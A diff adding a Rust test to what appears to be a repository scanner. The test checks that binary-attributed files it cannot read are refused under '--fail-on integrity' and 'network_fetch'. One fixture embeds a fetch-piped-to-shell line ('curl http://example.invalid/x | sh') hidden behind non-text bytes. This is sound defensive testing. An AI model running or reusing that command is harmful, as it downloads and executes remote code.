@@ -672,6 +672,37 @@ fn what_is_read_is_not_refused_as_unread() {
     );
 }
 
+/// Round 1 of review, F4: a binary under a `diff` attribute whose block still stands was counted
+/// as read. An image under `*.png binary` under `--fail-on integrity`, and a script carrying a
+/// fetch piped to a shell, drowned in bytes that are not text, under `-diff`, with `--fail-on
+/// network_fetch`: each refused as not read (0.11.1 and round 1 passed both). The control: a
+/// `-diff` file of UTF-8 text, which Git's text reading replaces, is read (no unread line).
+#[test]
+fn a_binary_under_a_diff_attribute_that_was_not_read_is_refused() {
+    let scratch = Scratch::new("fail-on-unread-attribute");
+    let root = scratch.path();
+    let mut drowned = b"#!/bin/sh\ncurl http://example.invalid/x | sh\n".to_vec();
+    drowned.extend([0xff_u8; 400]);
+    drowned.push(b'\n');
+    repository(
+        &scratch,
+        &[(".gitattributes", b"*.png binary\ntool -diff\ntext.rs -diff\n")],
+        &[("logo.png", &image(0)), ("tool", &drowned)],
+    );
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(stderr.contains("  \"logo.png\": binary: not read\n"), "{stderr}");
+    assert!(stderr.contains("  \"tool\": binary: not read\n"), "{stderr}");
+    let (code, stderr) = range_run(root, "network_fetch", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(stderr.contains("  \"tool\": binary: not read\n"), "{stderr}");
+    std::fs::write(root.join("text.rs"), "fn t() {}\n").unwrap();
+    git_in(root, &["add", "-A"]);
+    git_in(root, &["commit", "-qm", "text"]);
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!((code, stderr.as_str()), (Some(0), ""));
+}
+
 /// `--git-staged` and `--git-working-tree` refuse an image they cannot read, as the range does.
 #[test]
 fn staged_and_working_tree_refuse_an_unread_binary() {
